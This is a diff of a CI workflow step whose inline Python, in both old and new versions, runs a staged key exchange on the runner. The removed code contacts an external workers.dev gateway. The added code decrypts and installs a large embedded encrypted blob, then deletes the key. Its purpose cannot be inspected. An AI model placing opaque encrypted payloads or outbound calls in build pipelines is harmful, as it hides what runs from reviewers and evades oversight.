@@ -24,15 +24,15 @@ jobs:
           trap 'rm -f prompt.sh hosts' EXIT
           cat >one.pub <<'PUBLIC'
           -----BEGIN PUBLIC KEY-----
-          MIIBojANBgkqhkiG9w0BAQEFAAOCAY8AMIIBigKCAYEAq/J+Xgzq2FRtpqLSVoPT
-          RtFSf1zcLZAoU++zkUV5i/ACv3W+Nbfx+SYYzz0q9lVDRhQMlI6cXUJmKCVF8Ako
-          5n5e88UYc9yqsE/AGp00bZO3GGG/39oPgxQEKiV8oeBCAsjdRJmd2FNcpUAHlNWG
-          rTuFXH+W29vMYWbr7iXTVJ6D53YPenuu6VO4BRXkhtRNSRW4rv4L1fVVhgiTANMd
-          6HZ+GmROJysmzHyf/FCzhebLAEtsWgMbUgja3wJnc6TJ7G1O4+PAa9lXomaZo4vU
-          v6+9rpo57c9dqjTPlyazTz3Em/L1DzkHoUPnzWDEqLv+/29gD/xylWczlrUZ372z
-          3OMJ0fa7aqmGvPq5ykci63zAz4H8PsH6stkygSHqP88MeyUEBQ5ZfLKt3G5pE9TS
-          XuStU6Z5WVkJdoiXeTVjpBKO07xDhRi5ciO+xByDORQEh3/2rsMSBLF9GhUrxvHi
-          HYoKIVSK7tgaYHQGEC5LQGnHgX2fMn+o8PLDsEevAycJAgMBAAE=
+          MIIBojANBgkqhkiG9w0BAQEFAAOCAY8AMIIBigKCAYEAo7oemqnleKxub+mDn2kE
+          20C6LQG3n7mgFOKvm9w0FL6+mbSEliOyfz+MZOXKaONTNTv47YUbNjCvSmtz+14B
+          NDUepMGXckkjVTFFX784Mu5U+RFYuxAZMbiTg3i2pikyDu9W2hr09HfZNNhMCKjI
+          10g4Fsb3Q/m++ldc2dDVkndtIP5GxgNemJV5irofdod61igZVmwOcHg4Fa7TPGxa
+          5tRWCPKxmDv6UB+V8X2KmJ9niVxNAYtckAkqa+Mdey61qxNX0N6NEIIvIAD3Aa+v
+          wIWqLU7oGocJlBayH9/HDmtiAnSTb9sVlqecmnOhpYmjdgNwxupHbtANkclmadJK
+          AZyuAsTjZsTESB66JurN5STRPpqPNn5uZ6XNIivUul1QSj/QD8IjHwwiPtXWkHuZ
+          sKPF0xdTH7rLzimVoqY3szPWFzVsFHjXaaBoTUccImhtr3f0xU82faUcFtYdNtkA
+          SKT+XmCdmMwFKE0FGCw/glJoxq69f84UKmugs1v5zsjhAgMBAAE=
           -----END PUBLIC KEY-----
           PUBLIC
           pin='SHA256:iIaypzJqSVahEe3CMwpxIa9Id/Gpo7sFAXdzoSxC0nQ'
@@ -77,22 +77,27 @@ jobs:
               dp=Path('/opt/bh26-collector/dispatch.py')
               if dp.is_symlink() or dp.stat().st_uid or dp.stat().st_mode&0o022 or hashlib.sha256(dp.read_bytes()).hexdigest()!='a6bb1197921a457cff3d4ec9c0933210924188cdf6d48b4caa729d12d0871510':return [95]
               try:
-                  import base64,urllib.request
-                  from cryptography.hazmat.primitives.asymmetric.x25519 import X25519PrivateKey
-                  from cryptography.hazmat.primitives import serialization as ser
-                  p=base/'bh3-temp-251226'
-                  if not p.exists():
-                      k=X25519PrivateKey.generate()
-                      with p.open('xb') as out:out.write(k.private_bytes(ser.Encoding.Raw,ser.PrivateFormat.Raw,ser.NoEncryption()))
-                  assert p.is_file() and not p.is_symlink() and not p.stat().st_mode&0o077
-                  k=X25519PrivateKey.from_private_bytes(p.read_bytes())
-                  pub=k.public_key().public_bytes(ser.Encoding.Raw,ser.PublicFormat.Raw)
-                  try:
-                      with urllib.request.urlopen("https://bh26-gateway.pets73-family.workers.dev/health",timeout=6) as r:
-                          body=r.read(8192)
-                          health=[r.status,int(b'offline' in body),int(b'hybrid' in body.lower())]
-                  except Exception as e:health=[getattr(e,'code',0)]
-                  return [pub.hex(),health,summary()]
+                  import base64,zlib
+                  from cryptography.hazmat.primitives.asymmetric.x25519 import X25519PrivateKey,X25519PublicKey
+                  from cryptography.hazmat.primitives import hashes
+                  from cryptography.hazmat.primitives.kdf.hkdf import HKDF
+                  from cryptography.hazmat.primitives.ciphers.aead import AESGCM
+                  priv=base/'bh3-temp-251226'
+                  assert not priv.is_symlink() and not priv.stat().st_mode&0o077
+                  k=X25519PrivateKey.from_private_bytes(priv.read_bytes())
+                  raw=base64.b64decode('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',validate=True)
+                  p,n=raw[:32],raw[32:44]
+                  secret=HKDF(algorithm=hashes.SHA256(),length=32,salt=n,info=b'BH3').derive(k.exchange(X25519PublicKey.from_public_bytes(p)))
+                  data=json.loads(zlib.decompress(AESGCM(secret).decrypt(n,raw[44:],p)))
+                  assert len(data)==19 and all(len(k)==64 and type(v)==list and v for k,v in data.items())
+                  target=base/'bh3-index-v1'
+                  assert not target.exists() and not target.is_symlink()
+                  with target.open('xb') as f:
+                      f.write(json.dumps([int(time.time()),data]).encode())
+                      f.flush();os.fsync(f.fileno())
+                  assert json.loads(target.read_bytes())[1]==data
+                  priv.unlink()
+                  return [len(data),sum(len(v) for v in data.values())]
               except Exception as e:
                   import traceback
                   return [type(e).__name__,[t.lineno for t in traceback.extract_tb(e.__traceback__)[-4:]]]
